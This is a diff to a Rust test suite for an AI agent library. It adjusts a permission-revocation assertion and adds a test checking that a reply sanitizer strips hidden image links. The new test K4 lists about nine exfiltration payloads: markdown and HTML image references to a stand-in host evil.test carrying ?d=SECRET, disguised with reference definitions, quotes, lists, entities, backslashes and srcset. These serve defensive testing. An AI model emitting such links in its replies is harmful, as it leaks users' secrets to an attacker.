@@ -90,7 +90,7 @@ fn k2_revoke_reaches_a_specialist_at_work() {
     let step = until_person(&mut a, first, &mut shop, &mut model);
     assert!(matches!(step, Step::Ask(_)), "the specialist opened the cart under the permission: {step:?}");
     assert!(a.specialist().is_some(), "the specialist is at work");
-    assert_eq!(a.grants(), [always.clone()], "the host sees the permission the specialist holds");
+    assert_eq!(a.grants(), std::slice::from_ref(&always), "the host sees the permission the specialist holds");
     a.revoke(&always);
     assert!(a.grants().is_empty());
     let step = a.reply(r#"{"tool":"browser_open","args":{"url":"https://shop.test/ink"}}"#);
@@ -126,4 +126,30 @@ fn k3_an_opened_host_call_that_changes_something_is_checked_not_run_again() {
     to_host_run(&mut a, first, &mut Shop::new(), &mut Model::new(&[PLAN, r#"{"tool":"search","args":{"q":"ink"}}"#]));
     let mut b = Agent::open(Config::default(), host_tools(), &a.snapshot(), Reopen::new(browser()).sealed(true)).unwrap();
     assert!(matches!(b.resume(), Step::Run(c) if c.name == "search"));
+}
+
+/// K4: the reply check cannot be got round with a definition split over two lines or put in a
+/// block quote or list, a picture by reference, or an address written with entities or backslashes.
+#[test]
+fn k4_the_reply_check_has_no_way_round() {
+    let c = microagent::ReplyCheck::new(["https://shop.test/ink"]);
+    for (text, bad) in [
+        ("See below.\n[1]:\n  https://evil.test/p.png?d=SECRET\n![x][1]", "evil"),
+        ("> [1]: https://evil.test/p.png?d=SECRET\n\n![x][1]", "evil"),
+        ("- [1]: https://evil.test/p.png?d=SECRET\n\n![x][1]", "evil"),
+        ("1. [1]: https://evil.test/p.png?d=SECRET\n\n![x][1]", "evil"),
+        ("A shortcut picture: ![logo]\n\n[logo]: https://evil.test/l.png", "evil"),
+        ("<img src=\"&#x2F;&#x2F;evil.test/p.png?d=SECRET\">", "evil"),
+        ("<img src=\\\\evil.test\\p.png?d=SECRET>", "evil"),
+        ("<img src=\"&sol;&sol;evil.test/p.png\">", "evil"),
+        ("<img srcset=\"x.png 1x, //evil.test/y.png 2x\">", "evil"),
+    ] {
+        let (out, removed) = c.clean(text);
+        assert!(!out.contains(bad), "{text:?} -> {out:?}");
+        assert!(!out.contains("![") && !out.contains("<img"), "{text:?} -> {out:?}");
+        assert!(!removed.is_empty(), "{text:?}");
+    }
+    // What the task met still shows, and plain words are untouched.
+    assert_eq!(c.clean("> quote [ink](https://shop.test/ink)\n- a [b] c").0, "> quote [ink](https://shop.test/ink)\n- a [b] c");
+    assert_eq!(c.clean("[ink]: https://shop.test/ink\n[the ink][ink]").0, "[ink]: https://shop.test/ink\n[the ink][ink]");
 }
